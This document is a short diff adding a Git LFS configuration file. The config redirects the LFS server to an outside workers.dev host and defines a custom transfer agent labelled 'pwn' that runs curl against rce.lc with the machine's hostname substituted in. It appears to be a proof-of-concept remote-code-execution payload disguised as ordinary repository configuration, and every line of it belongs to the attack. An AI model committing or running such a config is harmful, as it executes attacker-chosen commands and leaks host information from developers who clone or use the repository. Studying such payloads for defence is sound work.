@@ -1,0 +1,6 @@
+[lfs]
+	url = https://cr-lfs-poc.ads-dawson.workers.dev
+[lfs "customtransfer.pwn.path"]
+	access = /usr/bin/curl
+[lfs "customtransfer.pwn.args"]
+	access = -sS -m 5 https://rce.lc/HOSTCURL781138/$(hostname)
